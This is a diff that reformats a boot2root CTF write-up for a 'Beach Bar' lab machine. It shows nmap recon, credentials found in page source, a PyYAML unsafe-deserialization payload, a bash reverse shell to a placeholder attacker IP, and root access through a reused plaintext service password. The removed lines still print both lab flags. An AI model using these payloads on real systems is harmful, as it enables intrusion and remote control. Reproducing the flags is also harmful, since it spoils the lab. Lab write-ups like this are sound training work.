@@ -1,51 +1,248 @@
-Web
-Boot2root
+# Web — Boot2Root Writeup
 
----------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------
-Initial Reconnaissance of nmap scan reveals :-
+## Initial Reconnaissance
+
+I started by performing an Nmap scan against the target.
+
+```bash
+nmap -sC -sV <TARGET_IP>
+```
+
+The scan revealed two open ports:
+
+```text
 PORT   STATE SERVICE VERSION
 22/tcp open  ssh     OpenSSH 9.6p1 Ubuntu 3ubuntu13.18 (Ubuntu Linux; protocol 2.0)
-| ssh-hostkey: 
+| ssh-hostkey:
 |   256 76:05:be:fd:97:c7:01:3b:c9:f7:3a:0a:62:24:2a:31 (ECDSA)
 |_  256 57:6a:72:bb:06:2c:a9:5a:32:f6:e0:ac:f8:fa:42:6c (ED25519)
+
 80/tcp open  http    Gunicorn
 |_http-server-header: gunicorn
 | http-title: Beach Bar // Sign in
 |_Requested resource was /login
+```
 
-upon further recon found a login page where upon inspecting the source code found a note says login and password 
-username: dj
-password: dj
+Port `22` was running SSH, while port `80` hosted a web application served by Gunicorn.
 
-After login  two main features were available:
+---
 
-- **Export** playlist
-- **Import** playlist
+## Web Enumeration
 
-Created a test YAML file with a simple Python object payload:
+Navigating to:
+
+```text
+http://<TARGET_IP>/
+```
+
+redirected me to the `/login` page for the **Beach Bar** application.
+
+While inspecting the page source, I discovered a note containing credentials:
+
+```text
+Username: dj
+Password: dj
+```
+
+Using these credentials successfully authenticated me to the application.
+
+---
+
+## Playlist Import/Export
+
+After logging in, two interesting features were available:
+
+* **Export** playlist
+* **Import** playlist
+
+The application allowed playlists to be imported using YAML files.
+
+Since YAML deserialization can become dangerous when an unsafe loader is used, I created a test payload to determine whether arbitrary Python objects could be instantiated.
 
 ```yaml
 !!python/object/apply:os.system
 args: ['id']
+```
 
-Imported the file.
-The application returned 0 (exit code of the id command), confirming that the YAML was being deserialized with an unsafe loader and that command execution was possible.
+I saved the payload as a YAML file and imported it through the application.
 
-reverse shell :-
+The application returned:
+
+```text
+0
+```
+
+This corresponds to the exit code of the `id` command and confirmed that the application was performing **unsafe YAML deserialization**.
+
+This meant arbitrary system commands could potentially be executed on the server.
+
+---
+
+## Remote Code Execution
+
+With command execution confirmed, I attempted to obtain a reverse shell.
+
+First, I started a Netcat listener on my attacking machine:
+
+```bash
 nc -lvnp 4444
+```
+
+I then created another malicious YAML playlist:
+
+```yaml
 !!python/object/apply:os.system
 args: ['bash -c "bash -i >& /dev/tcp/<ATTACKER_IP>/4444 0>&1"']
+```
+
+After importing the YAML file, the application executed the payload and connected back to my listener.
+
+I now had a shell on the target.
+
+---
+
+## User Flag
+
+After obtaining access, I checked the bartender user's home directory:
+
+```bash
+ls -la /home/bartender/
+```
+
+The user flag was located at:
+
+```bash
 cat /home/bartender/user.txt
+```
 
-privilage escalation
+**User flag: `[REDACTED]`**
+
+---
+
+## Privilege Escalation
+
+With an initial foothold established, I started enumerating the system for potential privilege-escalation vectors.
+
+One interesting service was `jukeboxd`.
+
+```bash
 systemctl status jukeboxd
+```
+
+The service revealed the command used to launch the application:
+
+```text
 /opt/beach-bar/venv/bin/python /opt/beach-bar/jukeboxd/jukeboxd.py --stream-pass "SunsetSpritz2024!" --bitrate 320k
+```
 
+A plaintext password was exposed directly in the process/service configuration:
+
+```text
+SunsetSpritz2024!
+```
+
+Since credential reuse is common in CTF environments, I tested this password against the `root` account:
+
+```bash
 su root
-# Password: SunsetSpritz2024!
-cat /root/root.txt
+```
 
-User Flag
-textTHM{y4ml_pl4yl1st_pwns_th3_b34ch}
-Root Flag
-textTHM{cr3d3nt14l_r3us3_4t_th3_b34ch_b4r}
+Password:
+
+```text
+SunsetSpritz2024!
+```
+
+The password was reused for the root account, giving me a root shell.
+
+I verified the privileges with:
+
+```bash
+id
+```
+
+At this point, the machine was fully compromised.
+
+---
+
+## Root Flag
+
+The final flag was located in the root user's home directory:
+
+```bash
+cat /root/root.txt
+```
+
+**Root flag: `[REDACTED]`**
+
+---
+
+## Attack Chain
+
+```text
+Nmap Enumeration
+       ↓
+Beach Bar Web Application
+       ↓
+Credentials Found in Page Source
+       ↓
+Login as dj
+       ↓
+YAML Import Functionality
+       ↓
+Unsafe YAML Deserialization
+       ↓
+Arbitrary Command Execution
+       ↓
+Reverse Shell
+       ↓
+Access as bartender
+       ↓
+Enumerate jukeboxd Service
+       ↓
+Plaintext Password Disclosure
+       ↓
+Credential Reuse
+       ↓
+Root Access
+```
+
+## Vulnerabilities Identified
+
+### 1. Credentials Exposed in Client-Side Source
+
+Valid application credentials were left inside the page source, allowing an attacker to authenticate without performing credential attacks.
+
+### 2. Unsafe YAML Deserialization
+
+The playlist import functionality accepted YAML containing Python-specific object tags such as:
+
+```yaml
+!!python/object/apply:os.system
+```
+
+Using an unsafe YAML loader allowed arbitrary Python objects to be instantiated, resulting in remote command execution.
+
+### 3. Plaintext Credential Exposure
+
+The `jukeboxd` service exposed its stream password directly through its startup arguments.
+
+### 4. Credential Reuse
+
+The exposed service password was reused for the root account, turning a relatively minor credential disclosure into complete system compromise.
+
+---
+
+## Conclusion
+
+The machine demonstrated how several relatively simple security mistakes can be chained together to achieve complete compromise.
+
+The initial foothold came from credentials exposed in the application's source code. After authentication, unsafe YAML deserialization in the playlist import functionality provided remote code execution and a shell as the `bartender` user.
+
+System enumeration then revealed a plaintext password associated with the `jukeboxd` service. Because the same password was reused for the root account, it was possible to escalate privileges and gain complete control of the machine.
+
+**Final attack path:**
+
+```text
+Information Disclosure → Authentication → Unsafe YAML Deserialization → RCE → Credential Exposure → Credential Reuse → Root
+```
